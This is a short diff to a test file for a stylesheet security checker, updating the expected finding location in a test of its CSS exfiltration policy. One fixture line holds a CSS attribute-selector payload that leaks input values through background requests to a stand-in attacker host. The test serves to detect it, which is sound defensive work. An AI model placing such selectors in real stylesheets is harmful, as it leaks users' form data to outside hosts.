@@ -108,7 +108,7 @@ describe("SCSS and Sass stylesheets", () => {
   test("checks compiled SCSS against the exfiltration policy", async () => {
     const run = (source: string) => check({ "main.scss": source }, "security/css-exfil")
     const unsafe = await run('input { &[value^="a"] { background: url("https://evil.example/a"); } }')
-    expect(unsafe.findings).toContainEqual(expect.objectContaining({ severity: "error", location: "main.scss" }))
+    expect(unsafe.findings).toContainEqual(expect.objectContaining({ severity: "error", location: "main.scss:1" }))
     expect((await run("input { &:focus { color: black; } }")).findings).toEqual([])
     expect((await run("input { color: $ink; }")).findings).toEqual([expect.objectContaining({ severity: "inconclusive", location: "main.scss:1" })])
   })
